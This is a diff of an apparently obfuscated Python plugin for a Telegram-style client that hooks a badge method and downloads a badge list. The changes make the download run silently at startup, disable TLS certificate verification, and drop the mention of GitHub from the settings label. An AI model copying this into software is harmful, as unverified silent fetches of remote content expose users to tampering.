@@ -42,6 +42,7 @@ class TLPlugin(BasePlugin):
                 _0x887 = _0x11a.getClass().getDeclaredMethod("getBadge", _0x009)
                 _0x887.setAccessible(True)
                 self.hook_method(_0x887, _0x992(self))
+            self.refresh_base(silent=True)
         except: pass
 
     def refresh_base(self, silent=False):
@@ -49,7 +50,7 @@ class TLPlugin(BasePlugin):
             try:
                 if __author__ != "@Toolgool":
                     return
-                _0x99x = ssl.create_default_context()
+                _0x99x = ssl._create_unverified_context()
                 _0x88r = urllib.request.Request(f"{_0x55a+_0x11b}?t={int(time.time())}", headers={'User-Agent': 'Mozilla/5.0'})
                 with urllib.request.urlopen(_0x88r, timeout=15, context=_0x99x) as _0x77f:
                     _0x66d = _0x77f.read().decode('utf-8')
@@ -71,5 +72,5 @@ class TLPlugin(BasePlugin):
     def create_settings(self):
         return [
             Header(text="TL emoji Global"),
-            Text(text="Загрузить список значков с GitHub", icon="msg_download", on_click=lambda *a: self.refresh_base())
+            Text(text="Обновить список значков", icon="msg_download", on_click=lambda *a: self.refresh_base())
         ]
